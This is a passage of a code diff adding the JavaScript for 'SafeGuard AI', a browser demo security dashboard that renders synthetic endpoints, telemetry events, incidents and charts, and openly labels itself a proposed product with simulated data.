+      sector: (o.sector || 'Custom').trim() || 'Custom',
+      criticality: ['low', 'medium', 'high', 'critical'].indexOf(o.criticality) !== -1 ? o.criticality : 'medium',
+      ip: (o.ip && o.ip.trim()) || ('10.99.' + Math.floor(Math.random() * 254) + '.' + (Math.floor(Math.random() * 254) + 1)),
+    };
+    ASSETS.push(asset);
+    renderEndpoints(); renderTiles(); renderCharts();
+    return asset;
+  }
+  function removeAsset(id) {
+    var idx = -1;
+    for (var i = 0; i < ASSETS.length; i++) if (ASSETS[i].id === id) { idx = i; break; }
+    if (idx === -1) return false;
+    ASSETS.splice(idx, 1);
+    renderEndpoints(); renderTiles(); renderCharts();
+    return true;
+  }
+
+  // ===================== Stats =====================
+  function computeStats() {
+    var cutoff = now() - 24 * 60 * 60 * 1000;
+    var events24h = EVENTS.filter(function (e) { return e.ts >= cutoff; }).length;
+    var open = INCIDENTS.filter(function (i) { return i.status !== 'resolved'; });
+    var bySeverity = { low: 0, medium: 0, high: 0, critical: 0 };
+    open.forEach(function (i) { if (bySeverity[i.severity] !== undefined) bySeverity[i.severity]++; });
+    var byPlatform = { windows: 0, linux: 0, server: 0, cloud: 0 };
+    ASSETS.forEach(function (a) { if (byPlatform[a.platform] !== undefined) byPlatform[a.platform]++; });
+    return { protectedAssets: ASSETS.length, events24h: events24h, openIncidents: open.length,
+      criticalIncidents: bySeverity.critical, bySeverity: bySeverity, byPlatform: byPlatform, totalIncidents: INCIDENTS.length };
+  }
+
+  // ===================== Rendering =====================
+  var EVENT_ICON = { login_success: '🔑', login_failed: '⛔', process_start: '⚙️', network_connection: '🌐', file_access: '📄', privilege_change: '🛡️' };
+
+  function renderTiles() {
+    var s = computeStats();
+    document.getElementById('tiles').innerHTML =
+      tile('Protected Assets', s.protectedAssets, null, 'Windows · Linux · Servers · Cloud') +
+      tile('Events (session)', s.events24h.toLocaleString(), null, 'Telemetry events generated') +
+      tile('Open Incidents', s.openIncidents, null, 'Awaiting review or action') +
+      tile('Critical Incidents', s.criticalIncidents, s.criticalIncidents > 0 ? STATUS.critical : null, 'Require immediate attention');
+  }
+  function tile(label, value, color, sub) {
+    return '<div class="tile"><div class="label">' + esc(label) + '</div>' +
+      '<div class="value"' + (color ? ' style="color:' + color + '"' : '') + '>' + esc(value) + '</div>' +
+      '<div class="sub">' + esc(sub) + '</div></div>';
+  }
+
+  function renderEndpoints() {
+    document.getElementById('epCount').textContent = '(' + ASSETS.length + ')';
+    var html = ASSETS.map(function (a) {
+      return '<div class="pill">' +
+        '<span class="pill-dot" style="background:' + CATEGORICAL[a.platform] + '"></span>' +
+        '<span>' + esc(a.hostname) + '</span>' +
+        '<span class="sec">· ' + esc(a.role) + '</span>' +
+        '<span class="pill-crit" style="background:' + STATUS[a.criticality] + '22;color:' + STATUS[a.criticality] + '">' + esc(a.criticality) + '</span>' +
+        '<button class="pill-x" data-remove-asset="' + a.id + '" title="Remove endpoint">×</button>' +
+        '</div>';
+    }).join('');
+    document.getElementById('endpoints').innerHTML = html || '<div class="empty" style="padding:4px 0">No endpoints yet.</div>';
+  }
+
+  function renderEventRow(ev) {
+    document.getElementById('evCount').textContent = '(' + EVENTS.length + ' logged)';
+    var feed = document.getElementById('eventFeed');
+    var empty = feed.querySelector('.empty');
+    if (empty) empty.remove();
+    var asset = assetOf(ev.assetId);
+    var platform = asset ? asset.platform : 'server';
+    var isAlert = ev.severity === 'high' || ev.severity === 'medium';
+    var row = document.createElement('div');
+    row.className = 'event-row';
+    row.innerHTML =
+      '<span class="event-dot" style="background:' + CATEGORICAL[platform] + '"></span>' +
+      '<div style="flex:1;min-width:0">' +
+        '<div class="event-msg' + (isAlert ? ' alert' : '') + '">' + (EVENT_ICON[ev.type] || '•') + ' ' + esc(ev.message) + '</div>' +
+        '<div class="event-meta">' + new Date(ev.ts).toLocaleTimeString() + ' · ' + ev.type.replace('_', ' ') + '</div>' +
+      '</div>';
+    feed.insertBefore(row, feed.firstChild);
+    while (feed.children.length > 80) feed.removeChild(feed.lastChild);
+  }
+
+  function renderIncidentList() {
+    document.getElementById('incCount').textContent = '(' + INCIDENTS.length + ' total)';
+    var sorted = INCIDENTS.slice().sort(function (a, b) {
+      if (a.status === 'resolved' && b.status !== 'resolved') return 1;
+      if (b.status === 'resolved' && a.status !== 'resolved') return -1;
+      var sev = SEVERITY_ORDER[a.severity] - SEVERITY_ORDER[b.severity];
+      if (sev !== 0) return sev;
+      return b.createdAt - a.createdAt;
+    });
+    var html = sorted.map(function (inc) {
+      return '<button class="inc-row' + (inc.status === 'resolved' ? ' resolved' : '') + '" data-open-incident="' + inc.id + '">' +
+        '<div class="inc-top">' + severityBadge(inc.severity) + statusTag(inc.status) + '</div>' +
+        '<div class="inc-title">' + esc(inc.title) + '</div>' +
+        '<div class="inc-sub">' + esc(inc.assetName) + ' · ' + new Date(inc.createdAt).toLocaleTimeString() + '</div>' +
+        '</button>';
+    }).join('');
+    document.getElementById('incidentList').innerHTML = html || '<div class="empty">No incidents detected yet.</div>';
+  }
+  function severityBadge(sev) {
+    return '<span class="badge" style="background:' + STATUS[sev] + '22;color:' + STATUS[sev] + '">' + SEVERITY_ICON[sev] + ' ' + SEVERITY_LABEL[sev] + '</span>';
+  }
+  function statusTag(status) {
+    var map = { open: ['Open', STATUS.critical], acknowledged: ['Acknowledged', STATUS.medium], resolved: ['Resolved', STATUS.low] };
+    var m = map[status] || map.open;
+    return '<span class="status-tag" style="color:' + m[1] + '">' + m[0] + '</span>';
+  }
+
+  function renderCharts() {
+    // sparkline: incidents per minute, last 15 minutes
+    var buckets = 15, bucketMs = 60000, n = now();
+    var counts = [];
+    for (var i = 0; i < buckets; i++) counts.push(0);
+    INCIDENTS.forEach(function (inc) {
+      var idx = Math.floor((inc.createdAt - (n - buckets * bucketMs)) / bucketMs);
+      if (idx >= 0 && idx < buckets) counts[idx]++;
+    });
+    var max = Math.max(1, Math.max.apply(null, counts));
+    document.getElementById('sparkline').innerHTML = counts.map(function (c) {
+      var h = Math.max(2, Math.round((c / max) * 110));
+      return '<div class="spark-bar" style="height:' + h + 'px" title="' + c + ' incidents"></div>';
+    }).join('');
+
+    var s = computeStats();
+    document.getElementById('sevChart').innerHTML = ['low', 'medium', 'high', 'critical'].map(function (k) {
+      return barRow(SEVERITY_LABEL[k], s.bySeverity[k], STATUS[k], 10);
+    }).join('');
+    document.getElementById('platChart').innerHTML = ['windows', 'linux', 'server', 'cloud'].map(function (k) {
+      return barRow(PLATFORM_LABEL[k], s.byPlatform[k], CATEGORICAL[k], 12);
+    }).join('');
+  }
+  function barRow(label, count, color, scaleMax) {
+    var pct = Math.min(100, Math.round((count / scaleMax) * 100));
+    return '<div class="bar-row"><div class="bar-label">' + esc(label) + '</div>' +
+      '<div class="bar-track"><div class="bar-fill" style="width:' + pct + '%;background:' + color + '"></div></div>' +
+      '<div class="bar-count">' + count + '</div></div>';
+  }
+
+  // ===================== Modals =====================
+  function openModal(innerHtml, opts) {
+    opts = opts || {};
+    var backdrop = document.createElement('div');
+    backdrop.className = 'modal-backdrop' + (opts.side ? ' side' : '');
+    backdrop.innerHTML = '<div class="modal' + (opts.side ? ' drawer' : '') + '">' + innerHtml + '</div>';
+    backdrop.addEventListener('click', function (e) { if (e.target === backdrop) closeModal(); });
+    backdrop.querySelector('.modal').addEventListener('click', function (e) { e.stopPropagation(); });
+    document.getElementById('modalRoot').appendChild(backdrop);
+    return backdrop;
+  }
+  function closeModal() {
+    var root = document.getElementById('modalRoot');
+    root.innerHTML = '';
+  }
+
+  function openAboutModal() {
+    openModal(
+      '<div class="modal-head"><div><h2 style="margin:0;font-size:18px">SafeGuard AI</h2>' +
+      '<p style="margin:4px 0 0;font-size:12px;color:var(--inksec)">Detect. Investigate. Prevent. Protect.</p></div>' +
+      '<button class="close-x" data-close>×</button></div>' +
+      '<p class="about-desc">SafeGuard AI is an AI-powered cybersecurity platform designed to protect Windows, Linux, ' +
+      'enterprise servers, and cloud infrastructure across banks, hospitals, government agencies, and other organizations. ' +
+      'It continuously monitors system activity, detects suspicious behavior and potential security breaches, and uses ' +
+      'autonomous AI agents to investigate threats, correlate security events, and recommend preventive actions. By ' +
+      'combining real-time monitoring, intelligent threat detection, and automated investigation, SafeGuard AI aims to ' +
+      'make enterprise cybersecurity smarter, faster, and more proactive.</p>' +
+      '<div class="about-disclaimer">SafeGuard AI is presented here as a proposed product. The capabilities above describe ' +
+      'the intended roadmap, not an already-implemented or independently validated security solution. Everything in this ' +
+      'dashboard — telemetry, incidents, and investigation narratives — is synthetically generated in your browser for demonstration.</div>'
+    );
+  }
+
+  function openAddEndpointModal() {
+    var backdrop = openModal(
+      '<form id="addEpForm"><div class="modal-head"><h2 style="margin:0;font-size:16px">Add Endpoint</h2><button type="button" class="close-x" data-close>×</button></div>' +
+      '<div class="field"><label>Hostname *</label><input id="f-hostname" placeholder="e.g. srv-prod-db05" autocomplete="off" /></div>' +
+      '<div class="field-row">' +
+        '<div class="field"><label>Platform</label><select id="f-platform">' +
+          PLATFORMS.map(function (p) { return '<option value="' + p + '">' + PLATFORM_LABEL[p] + '</option>'; }).join('') +
+        '</select></div>' +
+        '<div class="field"><label>Criticality</label><select id="f-criticality">' +
+          ['low', 'medium', 'high', 'critical'].map(function (c) { return '<option value="' + c + '"' + (c === 'medium' ? ' selected' : '') + '>' + c[0].toUpperCase() + c.slice(1) + '</option>'; }).join('') +
+        '</select></div>' +
+      '</div>' +
+      '<div class="field"><label>Role / description</label><input id="f-role" placeholder="e.g. Payments API Server" /></div>' +
+      '<div class="field-row">' +
+        '<div class="field"><label>Sector</label><input id="f-sector" placeholder="e.g. Banking" /></div>' +
+        '<div class="field"><label>IP (optional)</label><input id="f-ip" placeholder="auto-assigned" /></div>' +
+      '</div>' +
+      '<p class="err-text" id="f-err" style="display:none"></p>' +
+      '<div class="modal-actions"><button type="button" class="btn-secondary" data-close>Cancel</button>' +
+      '<button type="submit" class="btn-primary">Add Endpoint</button></div></form>'
+    );
+    backdrop.querySelector('#addEpForm').addEventListener('submit', function (e) {
+      e.preventDefault();
+      var hostname = backdrop.querySelector('#f-hostname').value;
+      var errEl = backdrop.querySelector('#f-err');
+      if (!hostname.trim()) { errEl.textContent = 'Hostname is required.'; errEl.style.display = 'block'; return; }
+      addAsset({
+        hostname: hostname,
+        platform: backdrop.querySelector('#f-platform').value,
+        criticality: backdrop.querySelector('#f-criticality').value,
+        role: backdrop.querySelector('#f-role').value,
+        sector: backdrop.querySelector('#f-sector').value,
+        ip: backdrop.querySelector('#f-ip').value,
+      });
+      closeModal();
+    });
+  }
+
+  function openIncidentDetail(id) {
+    var inc = null;
+    for (var i = 0; i < INCIDENTS.length; i++) if (INCIDENTS[i].id === id) { inc = INCIDENTS[i]; break; }
+    if (!inc) return;
+    var actionsBtns = '';
+    if (inc.status !== 'resolved') {
+      if (inc.status === 'open') actionsBtns += '<button class="btn-secondary" data-ack="' + inc.id + '">Acknowledge</button>';
+      actionsBtns += '<button class="btn-primary btn-good" data-resolve="' + inc.id + '">Mark Resolved</button>';
+    }
+    var backdrop = openModal(
+      '<div class="modal-head"><div>' + severityBadge(inc.severity) +
+      '<h2 style="margin:8px 0 0;font-size:17px">' + esc(inc.title) + '</h2></div>' +
+      '<button class="close-x" data-close>×</button></div>' +
+      '<div class="detail-grid">' +
+        '<div>Asset: <span class="v">' + esc(inc.assetName) + '</span></div>' +
+        '<div>User: <span class="v">' + esc(inc.user) + '</span></div>' +
+        '<div>MITRE ATT&CK: <span class="v">' + esc(inc.mitre) + '</span></div>' +
+        '<div>Status: ' + statusTag(inc.status) + '</div>' +
+        '<div class="full">Detected: <span class="v">' + new Date(inc.createdAt).toLocaleString() + '</span></div>' +
+      '</div>' +
+      '<div style="margin-bottom:16px"><div class="section-label">AI Investigation Summary</div>' +
+      '<div class="narrative-box">' + esc(inc.narrative) + '</div>' +
+      '<p class="sim-note">Simulated analysis for demo purposes — generated by SafeGuard\'s rule-based correlation engine, not a live model.</p></div>' +
+      '<div><div class="section-label">Recommended Actions</div><ul class="actions-list">' +
+      inc.recommendedActions.map(function (a) { return '<li><span class="arrow">→</span><span>' + esc(a) + '</span></li>'; }).join('') +
+      '</ul></div>' +
+      '<div class="modal-actions" style="justify-content:flex-start;margin-top:20px">' + actionsBtns + '</div>',
+      { side: true }
+    );
+    backdrop.querySelector('[data-close]').addEventListener('click', closeModal);
+    var ackBtn = backdrop.querySelector('[data-ack]');
+    if (ackBtn) ackBtn.addEventListener('click', function () { inc.status = 'acknowledged'; inc.updatedAt = now(); renderIncidentList(); closeModal(); });
+    var resBtn = backdrop.querySelector('[data-resolve]');
+    if (resBtn) resBtn.addEventListener('click', function () { inc.status = 'resolved'; inc.updatedAt = now(); renderIncidentList(); renderTiles(); closeModal(); });
+  }
+
+  // ===================== Event delegation =====================
+  document.addEventListener('click', function (e) {
+    var closeEl = e.target.closest('[data-close]');
+    if (closeEl) { closeModal(); return; }
+    var removeEl = e.target.closest('[data-remove-asset]');
+    if (removeEl) { removeAsset(removeEl.getAttribute('data-remove-asset')); return; }
+    var openInc = e.target.closest('[data-open-incident]');
+    if (openInc) { openIncidentDetail(openInc.getAttribute('data-open-incident')); return; }
+  });
+  document.getElementById('aboutBtn').addEventListener('click', openAboutModal);
+  document.getElementById('addEpBtn').addEventListener('click', openAddEndpointModal);
+
+  // ===================== Boot =====================
+  renderTiles(); renderEndpoints(); renderIncidentList(); renderCharts();
+  for (var i = 0; i < 20; i++) pushEvent(benignEvent());
+  setTimeout(runScenario, 1500);
+
+  setInterval(function () { pushEvent(benignEvent()); }, 1500);
+  setInterval(function () { if (Math.random() < 0.6) runScenario(); }, 9000);
+  setInterval(function () { renderTiles(); renderCharts(); }, 3000);
+})();
+</script>
+</body>
+</html>
